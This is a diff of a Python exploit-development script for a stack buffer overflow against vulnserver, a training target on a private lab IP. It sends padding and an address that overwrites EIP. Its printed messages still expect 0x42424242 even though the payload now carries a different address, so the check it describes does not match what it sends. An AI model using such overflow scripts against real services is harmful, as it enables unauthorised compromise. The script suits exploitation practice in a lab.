@@ -1,21 +1,29 @@
-#!/usr/bin/python3
+#!/usr/bin/env python3
 import socket
 
-TARGET_IP   = '10.10.4.64'  # Your vulnserver IP
-TARGET_PORT = 9999          # Your vulnserver Port
+TARGET_IP   = "10.10.4.64"  # CHANGE
+TARGET_PORT = 9999
 
-# FULL EIP OVERWRITE: 148 padding + BBBB (EBP) + BBBB (EIP)
-payload = b"A" * 148 + b"BBBB" + b"BBBB"  
+OFFSET_EIP  = 152          # CHANGE: the exact EIP offset you discovered
 
-print("=== FINAL EIP CONTROL TEST ===")
-print(f"Sending: 148 A's + BBBB(EBP) + BBBB(EIP)")
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.settimeout(5)
-s.connect((TARGET_IP, TARGET_PORT))
-s.send(payload)
-try:
-    s.recv(1024)
-    print("No crash - Offset wrong")
-except:
-    print("SERVER CRASHED - CHECK EIP!")
-s.close()
+def main():
+    padding  = b"A" * OFFSET_EIP
+    # eip_test = b"BBBB"      # 0x42424242
+    eip_test = b"\xA7\x14\x5C\x74"
+    tail     = b"C" * 20
+
+    payload = padding + eip_test + tail
+
+    print(f"[*] Sending {len(payload)} bytes to confirm EIP overwrite...")
+    s = socket.socket()
+    s.connect((TARGET_IP, TARGET_PORT))
+    s.sendall(payload)
+    s.close()
+
+    print("[*] Check the crash:")
+    print("  - EIP should be 0x42424242 (BBBB).")
+    print("  - If yes, OFFSET_EIP is correct.")
+    print("  - If not, adjust OFFSET_EIP and try again.")
+
+if __name__ == "__main__":
+    main()
